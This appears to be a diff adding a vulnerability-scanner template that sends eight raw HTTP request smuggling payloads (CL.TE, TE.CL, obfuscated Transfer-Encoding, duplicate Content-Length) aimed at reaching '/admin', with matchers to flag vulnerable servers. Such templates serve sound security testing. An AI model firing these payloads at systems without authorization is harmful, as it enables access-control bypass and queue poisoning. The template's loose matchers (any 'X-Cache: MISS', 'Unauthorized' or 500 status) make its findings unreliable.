@@ -1,0 +1,178 @@
+id: http-request-smuggling
+
+info:
+  name: HTTP Request Smuggling (CL.TE & TE.CL)
+  author: m0erbye
+  severity: critical
+  description: |
+    Detects HTTP request smuggling vulnerabilities using Content-Length and Transfer-Encoding
+    header discrepancies (CL.TE and TE.CL attacks).
+  reference:
+    - https://portswigger.net/web-security/request-smuggling
+    - https://portswigger.net/research/http-desync-attacks-request-smuggling-reborn
+  tags: http-smuggling,desync,http,protocol
+  metadata:
+    max-request: 12
+
+http:
+  - raw:
+      # Test 1: CL.TE Attack - Front-end uses Content-Length, Back-end uses Transfer-Encoding
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 49
+        Transfer-Encoding: chunked
+        
+        0
+        
+        GET /admin HTTP/1.1
+        X-Ignore: X
+
+      # Test 2: TE.CL Attack - Front-end uses Transfer-Encoding, Back-end uses Content-Length
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 4
+        Transfer-Encoding: chunked
+        
+        5c
+        GET /admin HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 10
+        
+        x=
+        0
+        
+        
+
+      # Test 3: CL.TE with obfuscated Transfer-Encoding
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 49
+        Transfer-Encoding: xchunked
+        
+        0
+        
+        GET /admin HTTP/1.1
+        X-Ignore: X
+
+      # Test 4: TE.CL with space before chunked
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 4
+        Transfer-Encoding: chunked
+        
+        5c
+        GET /admin HTTP/1.1
+        Host: {{Hostname}}
+        
+        0
+        
+        
+
+      # Test 5: Dual Content-Length headers
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 6
+        Content-Length: 0
+        
+        SMUGGLED
+
+      # Test 6: CL.TE with malformed chunked
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 48
+        Transfer-Encoding: chunked
+        
+        0
+        
+        GET /admin HTTP/1.1
+        Foo: bar
+
+      # Test 7: HTTP/2 smuggling via downgrade
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 0
+        Transfer-Encoding: chunked
+        
+        5
+        SMUGGLED
+        0
+        
+        
+
+      # Test 8: Newline obfuscation
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Length: 49
+        Transfer-Encoding:
+         chunked
+        
+        0
+        
+        GET /admin HTTP/1.1
+        X-Ignore: X
+
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: dsl
+        name: time_delay_detection
+        dsl:
+          - 'duration>=10'
+          - 'status_code == 200'
+        condition: and
+
+      - type: word
+        name: admin_access
+        part: body
+        words:
+          - 'Admin Panel'
+          - 'Administration'
+          - 'Dashboard'
+          - 'Unauthorized' 
+        condition: or
+
+      - type: word
+        name: response_queue_poisoning
+        part: header
+        words:
+          - 'X-Cache: HIT'
+          - 'X-Cache: MISS'
+        condition: or
+
+      - type: regex
+        name: error_messages
+        part: body
+        regex:
+          - 'Invalid.*Content-Length'
+          - 'Invalid.*Transfer-Encoding'
+          - 'Conflicting.*headers'
+        condition: or
+
+      - type: status
+        status:
+          - 400
+          - 413
+          - 500
+          - 502
+        condition: or
+
+    extractors:
+      - type: kval
+        kval:
+          - X_Cache
+          - Content_Length
+          - Transfer_Encoding
+
+      - type: dsl
+        dsl:
+          - 'duration'
+          - 'status_code'
